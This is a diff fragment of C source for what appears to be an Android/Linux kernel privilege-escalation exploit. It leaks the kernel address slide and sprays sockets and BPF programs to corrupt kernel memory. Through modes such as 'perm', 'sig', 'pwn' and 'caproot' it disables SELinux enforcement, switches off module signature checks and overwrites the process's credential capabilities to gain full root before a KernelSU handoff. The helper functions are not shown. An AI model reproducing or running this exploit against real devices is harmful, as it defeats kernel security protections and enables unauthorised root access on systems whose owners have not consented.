+    if (!g_slide) { write_marker("stage_abort", "slide leak failed\n"); park_forever("slide leak failed"); }
+    g_ktext = KTEXT_LINK_VA + g_slide;
+    logmsg("[*] ktext=%#llx port_base=%d", (unsigned long long)g_ktext, g_port_base);
+
+    if (!strcmp(mode, "slide")) {
+        char sb[64]; snprintf(sb, sizeof(sb), "%#llx\n", (unsigned long long)g_slide);
+        write_marker("slide.txt", sb);
+        return 0;
+    }
+
+    struct sock_filter *prog = calloc(4096, sizeof(*prog));
+    prep_spray_sockets();
+
+    if (!strcmp(mode, "perm")) {
+        char mb[160];
+        int r = run_until_one_rootgate(g_ktext + OFF_SELINUX_STATE, 0x100, check_selinux_perm, "selinux_perm", max_att, prog);
+        int ok = check_selinux_perm();
+        snprintf(mb, sizeof(mb), "r=%d ok=%d slide=%#llx pid=%d\n", r, ok, (unsigned long long)g_slide, getpid());
+        write_marker(ok ? "perm_ok" : "perm_nohit", mb);
+        sync();
+        logmsg("[*] perm worker finished r=%d ok=%d -> park", r, ok);
+        park_forever("perm worker done");
+    }
+
+    if (!strcmp(mode, "sig")) {
+        char mb[160];
+        if (!check_selinux_perm()) { logmsg("[-] sig mode needs Permissive"); write_marker("sig_needperm", "1\n"); return 12; }
+        int r = run_until_one_rootgate(g_ktext + OFF_SIG_ENFORCE, 1, check_sig_enforce_off, "sig_enforce_off", max_att, prog);
+        int ok = check_sig_enforce_off();
+        snprintf(mb, sizeof(mb), "r=%d ok=%d slide=%#llx pid=%d\n", r, ok, (unsigned long long)g_slide, getpid());
+        write_marker(ok ? "sig_ok" : "sig_nohit", mb);
+        sync();
+        logmsg("[*] sig worker finished r=%d ok=%d -> park", r, ok);
+        park_forever("sig worker done");
+    }
+
+    if (!strcmp(mode, "pwn")) {
+        write_marker("pwn_started", "1\n");
+        sync();
+        int ok_perm = 0, ok_sig = 0, ok_cap = 0;
+        for (int r = 0; r < 4 && !ok_perm; r++) {
+            if (check_selinux_perm()) { ok_perm = 1; break; }
+            logmsg("[pwn] perm round %d ...", r);
+            run_until_one_rootgate(g_ktext + OFF_SELINUX_STATE, 0x100, check_selinux_perm, "selinux_perm", max_att, prog);
+            ok_perm = check_selinux_perm();
+            sync(); sync();
+            drain_spray_sockets();
+        }
+        logmsg("[pwn] after perm stage ok=%d", ok_perm);
+        write_marker("pwn_perm_state", ok_perm ? "perm_ok\n" : "perm_fail\n");
+        sync(); sync();
+        if (!ok_perm) park_forever("pwn perm failed");
+
+        for (int r = 0; r < 4 && !ok_sig; r++) {
+            if (check_sig_enforce_off()) { ok_sig = 1; break; }
+            logmsg("[pwn] sig round %d ...", r);
+            run_until_one_rootgate(g_ktext + OFF_SIG_ENFORCE, 1, check_sig_enforce_off, "sig_enforce_off", max_att, prog);
+            ok_sig = check_sig_enforce_off();
+            sync(); sync();
+            drain_spray_sockets();
+        }
+        logmsg("[pwn] after sig stage ok=%d", ok_sig);
+        write_marker("pwn_sig_state", ok_sig ? "sig_ok\n" : "sig_fail\n");
+        sync(); sync();
+        if (!ok_sig) park_forever("pwn sig failed");
+
+        uint64_t cred = leak_self_cred();
+        if (!cred) {
+            write_marker("pwn_cap_state", "cred_fail\n");
+            sync(); sync();
+            park_forever("pwn cred leak failed");
+        }
+        logmsg("[pwn] self cred=%#llx", (unsigned long long)cred);
+        for (int r = 0; r < 4 && !ok_cap; r++) {
+            unsigned long long cur = read_cap_eff();
+            uint32_t amt = (uint32_t)(cur + 1ULL);
+            logmsg("[pwn] cap_low round %d cur=%#llx amt=%#x ...", r, cur, amt);
+            run_until_one_rootgate(cred + CAP_EFF_OFF, amt, check_cap_eff, "cap_effective_low", max_att, prog);
+            unsigned long long ce = read_cap_eff();
+            ok_cap = ((ce & 0xffffffffULL) == 0xffffffffULL);
+            logmsg("[pwn] cap_low round %d ce=%#llx ok=%d", r, ce, ok_cap);
+            sync(); sync();
+            drain_spray_sockets();
+        }
+        logmsg("[pwn] final CapEff=%#llx ok_cap=%d", read_cap_eff(), ok_cap);
+        write_marker("pwn_cap_state", ok_cap ? "cap_ok\n" : "cap_fail\n");
+        sync(); sync();
+        if (!ok_cap) park_forever("pwn cap failed");
+
+        start_klog_streamer();
+        usleep(200000);
+        ksu_handoff();
+        return 0;
+    }
+
+    if (!strcmp(mode, "caproot")) {
+        if (!check_selinux_perm()) { logmsg("[-] caproot needs Permissive"); return 12; }
+        if (!check_sig_enforce_off()) { logmsg("[-] caproot needs sig_enforce off first"); write_marker("cap_need_sig", "1\n"); return 13; }
+        uint64_t cred = leak_self_cred();
+        if (!cred) {
+            write_marker("cred_fail", "cred leak failed\n");
+            sync();
+            park_forever("cred leak failed");
+        }
+        logmsg("[+] self cred = %#llx, writing cap_effective low (one root_gate max)...", (unsigned long long)cred);
+        int r1 = run_until_one_rootgate(cred + CAP_EFF_OFF, 1, check_cap_eff, "cap_effective_low", max_att, prog);
+        unsigned long long ce1 = read_cap_eff();
+        logmsg("[*] cap low phase r=%d CapEff=%#llx", r1, ce1);
+        if ((ce1 & 0xffffffffULL) == 0) {
+            char mb[128]; snprintf(mb, sizeof(mb), "r=%d CapEff=%#llx cred=%#llx\n", r1, ce1, (unsigned long long)cred);
+            write_marker("cap_nohit", mb);
+            sync();
+            park_forever("cap low nohit -> park immediately");
+        }
+
+        /* Low caps obtained. Drain previous AF_UNIX spray skbs safely before next spray; leave old sockets open. */
+        drain_spray_sockets();
+        logmsg("[*] starting cap high phase (cred+0x3c for CAP_SYSLOG)...");
+        int r2 = run_until_one_rootgate(cred + CAP_EFF_OFF + 4, 1, check_cap_eff_high, "cap_effective_high", max_att, prog);
+        unsigned long long ce2 = read_cap_eff();
+        logmsg("[*] cap high phase r=%d CapEff=%#llx", r2, ce2);
+        if (((ce2 >> 32) & 0xffffffffULL) == 0) {
+            char mb[128]; snprintf(mb, sizeof(mb), "r=%d CapEff=%#llx cred=%#llx\n", r2, ce2, (unsigned long long)cred);
+            write_marker("caph_nohit", mb);
+            sync();
+            park_forever("cap high nohit -> park immediately");
+        }
+
+        logmsg("[+] FULL CAP_EFF obtained! cap_eff=%#llx -> start klog streamer & handoff", ce2);
+        start_klog_streamer();
+        usleep(400000);
+        ksu_handoff();
+        return 0;
+    }
+
+    logmsg("unknown mode %s", mode);
+    return 2;
+}
